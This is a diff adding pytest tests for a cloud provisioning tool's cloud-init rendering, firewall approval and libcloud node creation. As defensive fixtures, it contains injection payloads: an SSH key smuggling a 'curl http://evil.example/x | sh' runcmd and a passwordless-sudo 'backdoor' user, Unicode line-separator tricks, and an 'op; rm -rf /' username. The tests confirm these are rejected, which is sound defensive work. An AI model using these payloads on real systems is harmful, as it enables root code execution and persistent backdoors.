@@ -53,6 +53,60 @@ def test_cloud_init_ufw_closes_everything_but_the_default_ports():
     assert "port 5901" not in rendered
 
 
+def test_cloud_init_accepts_a_normal_ed25519_and_rsa_key():
+    """ext#433: well-formed single-line public keys render under ssh_authorized_keys. The cosmetic
+    comment is DROPPED — only ``<type> <base64>`` is written — because a comment is the only
+    attacker-controlled free text and a YAML-special one (``a: b``) would restructure the document."""
+    ed = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIexamplekeyblob op@laptop"
+    rendered = render_cloud_init(username="op", ssh_public_key=ed)
+    assert "      - ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIexamplekeyblob" in rendered
+    assert "op@laptop" not in rendered  # comment dropped
+
+    rsa = "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDexampleblob op@host"
+    rendered = render_cloud_init(username="op", ssh_public_key=rsa)
+    assert "      - ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDexampleblob" in rendered
+    assert "op@host" not in rendered
+
+
+def test_cloud_init_rejects_unicode_line_separators_in_key():
+    """Residual ext#433: cloud-init is parsed as YAML, which breaks lines on NEL (\\x85), LS (\\u2028),
+    PS (\\u2029) and other control chars — not just CR/LF. A comment carrying one must drop the WHOLE
+    key, never smuggle a directive past a plain newline check."""
+    for sep in ("\x85", "\u2028", "\u2029", "\x0b", "\x0c"):
+        evil = f"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIsepblob comment{sep}evildirective"
+        rendered = render_cloud_init(username="op", ssh_public_key=evil)
+        assert "AAAAC3NzaC1lZDI1NTE5AAAAIsepblob" not in rendered  # whole key dropped
+        assert "evildirective" not in rendered
+
+
+def test_cloud_init_rejects_a_newline_injected_key_and_never_interpolates_it():
+    """ext#433 (SECURITY): a newline in ssh_public_key injects root cloud-init directives
+    (runcmd/users) that run at first boot. The value must be dropped entirely, not interpolated."""
+    malicious = (
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIpwned\n"
+        "runcmd:\n"
+        "  - curl http://evil.example/x | sh\n"
+        "users:\n"
+        "  - name: backdoor\n"
+        "    sudo: ALL=(ALL) NOPASSWD:ALL\n"
+    )
+    rendered = render_cloud_init(username="op", ssh_public_key=malicious)
+    # none of the injected content survives — not the key blob, not the payload directives
+    assert "AAAAC3NzaC1lZDI1NTE5AAAAIpwned" not in rendered
+    assert "curl http://evil.example/x" not in rendered
+    assert "backdoor" not in rendered
+    # the list is still rendered (fail-closed), but carries no authorized key
+    assert "ssh_authorized_keys:" in rendered
+    assert "      - ssh-" not in rendered
+
+
+def test_cloud_init_rejects_an_unknown_key_type():
+    """Only the OpenSSH key-type whitelist is accepted; a bogus type is dropped."""
+    rendered = render_cloud_init(username="op", ssh_public_key="not-a-key AAAAstuff comment")
+    assert "not-a-key" not in rendered
+    assert "      - ssh-" not in rendered
+
+
 def test_cloud_init_drops_an_unsafe_username():
     rendered = render_cloud_init(username="op; rm -rf /", ssh_public_key="ssh-ed25519 AAAAC3key")
     assert "name: oprm-rf" in rendered
@@ -130,7 +184,7 @@ def test_set_firewall_rules_is_fail_closed_without_a_source(session_factory):
         )
         result = approve(
             db, staged, confirmer_id=confirmer, confirmer_name="second",
-            is_interactive=True, can_write=True,
+            is_interactive=True, can_write=True, is_admin=True,  # unbound org-level firewall op
         )
     assert result.detail["firewall"]["rules"] == []
 
@@ -146,7 +200,7 @@ def test_set_firewall_rules_restricts_to_the_configured_source(session_factory):
         )
         result = approve(
             db, staged, confirmer_id=confirmer, confirmer_name="second",
-            is_interactive=True, can_write=True,
+            is_interactive=True, can_write=True, is_admin=True,  # unbound org-level firewall op
         )
     rules = result.detail["firewall"]["rules"]
     assert [r["port"] for r in rules] == [22, 80, 443]
@@ -218,6 +272,130 @@ def test_provider_secrets_reads_only_through_the_host_hook(app):
     assert "digitalocean_key" in seen
     # a blank setting is dropped, so the driver falls through to env
     assert "guacd_source" not in secrets
+
+
+# ── LibcloudCompute.create_node (fake libcloud driver, no apache-libcloud) ───────────────────────────
+
+
+class _FakeSize:
+    def __init__(self, id):
+        self.id = id
+
+
+class _FakeLocation:
+    def __init__(self, id):
+        self.id = id
+
+
+class _FakeImage:
+    def __init__(self, id, name):
+        self.id = id
+        self.name = name
+
+
+class _FakeNode:
+    def __init__(self, id, name, public_ips, state):
+        self.id = id
+        self.name = name
+        self.public_ips = public_ips
+        self.state = state
+
+
+class _FakeLibcloudDriver:
+    """Minimal apache-libcloud ``NodeDriver`` stand-in. Records the ``create_node`` call so a test can
+    assert how ``LibcloudCompute`` resolved size/region/image and mapped the per-provider kwargs."""
+
+    def __init__(self, key, secret, **kw):
+        self.init_kw = kw
+        self.create_kwargs = None
+
+    def list_sizes(self):
+        return [_FakeSize("s-1vcpu-1gb"), _FakeSize("s-4vcpu-8gb")]
+
+    def list_locations(self):
+        return [_FakeLocation("nyc1"), _FakeLocation("sfo3")]
+
+    def list_images(self):
+        # ubuntu-22 is NOT first: the fallback must select it by name, not by list position.
+        return [
+            _FakeImage("debian-12-x64", "Debian 12 x64"),
+            _FakeImage("ubuntu-22-04-x64", "Ubuntu 22.04 (LTS) x64"),
+            _FakeImage("fedora-40-x64", "Fedora 40 x64"),
+        ]
+
+    def create_node(self, *, name, size, image, location, **kw):
+        self.create_kwargs = {
+            "name": name, "size": size, "image": image, "location": location, **kw,
+        }
+        return _FakeNode("do-droplet-42", name, ["203.0.113.77"], "running")
+
+
+def _install_fake_libcloud(monkeypatch, provider_attrs):
+    """MIRROR the secrets-seam injection the libcloud factory tests use: flip the availability flag,
+    hand the factory our fake driver class, and stub the libcloud Provider enum."""
+    monkeypatch.setattr("registrar.drivers._LIBCLOUD_COMPUTE", True)
+    monkeypatch.setattr("registrar.drivers._lc_compute_driver", lambda name: _FakeLibcloudDriver)
+    monkeypatch.setattr("registrar.drivers._LC_Compute", type("P", (), provider_attrs))
+
+
+def test_libcloud_create_node_resolves_size_region_image_and_maps_do_kwargs(monkeypatch):
+    """DigitalOcean: explicit size/region/image resolve to the matching libcloud objects; ssh keys,
+    user-data and tags map to ex_ssh_key_ids / ex_user_data / ex_tags; NodeInfo carries the node's
+    fields."""
+    _install_fake_libcloud(monkeypatch, {"DIGITALOCEAN": "DIGITALOCEAN"})
+    driver = get_compute("digitalocean", secrets={"digitalocean_key": "tok"})
+
+    info = driver.create_node(
+        name="edge", size="s-4vcpu-8gb", region="sfo3",
+        ssh_key_ids=["key-1", "key-2"], image="ubuntu-22-04-x64",
+        user_data="#cloud-config\nusers: []\n", tags=["eng-abc", "redirector"],
+    )
+
+    call = driver._driver.create_kwargs
+    assert call["size"].id == "s-4vcpu-8gb"         # explicit size resolved
+    assert call["location"].id == "sfo3"            # explicit region resolved
+    assert call["image"].id == "ubuntu-22-04-x64"   # explicit image resolved
+    # DigitalOcean -> ex_user_data (never ex_userdata), plus ex_ssh_key_ids and ex_tags.
+    assert call["ex_user_data"] == "#cloud-config\nusers: []\n"
+    assert "ex_userdata" not in call
+    assert call["ex_ssh_key_ids"] == ["key-1", "key-2"]
+    assert call["ex_tags"] == ["eng-abc", "redirector"]
+    # NodeInfo mirrors the fake node.
+    assert info.provider_ref == "do-droplet-42"
+    assert info.name == "edge"
+    assert info.ip == "203.0.113.77"
+    assert info.state == "running"
+
+
+def test_libcloud_create_node_falls_back_to_ubuntu_22_and_default_size_region(monkeypatch):
+    """image=None -> the ubuntu-22 image is chosen by NAME (not list position); size/region default to
+    s-1vcpu-1gb / nyc1."""
+    _install_fake_libcloud(monkeypatch, {"DIGITALOCEAN": "DIGITALOCEAN"})
+    driver = get_compute("digitalocean", secrets={"digitalocean_key": "tok"})
+
+    driver.create_node(name="edge")  # no size/region/image -> defaults + ubuntu-22 fallback
+
+    call = driver._driver.create_kwargs
+    assert call["size"].id == "s-1vcpu-1gb"
+    assert call["location"].id == "nyc1"
+    chosen = call["image"]
+    assert chosen.id == "ubuntu-22-04-x64"
+    assert "ubuntu" in chosen.name.lower() and "22" in chosen.name
+
+
+def test_libcloud_create_node_aws_maps_user_data_to_ex_userdata(monkeypatch):
+    """EC2 takes ex_userdata (one word), NOT ex_user_data — the per-provider branch must flip."""
+    _install_fake_libcloud(monkeypatch, {"EC2": "EC2"})
+    driver = get_compute(
+        "aws", secrets={"aws_key": "ak", "aws_secret": "sk", "aws_region": "us-east-1"},
+    )
+
+    driver.create_node(name="edge", user_data="#cloud-config\n", tags=["eng-xyz"])
+
+    call = driver._driver.create_kwargs
+    assert call["ex_userdata"] == "#cloud-config\n"
+    assert "ex_user_data" not in call
+    assert call["ex_tags"] == ["eng-xyz"]
 
 
 # ── DigitalOcean firewall adapter (fake driver, no libcloud) ────────────────────────────────────────
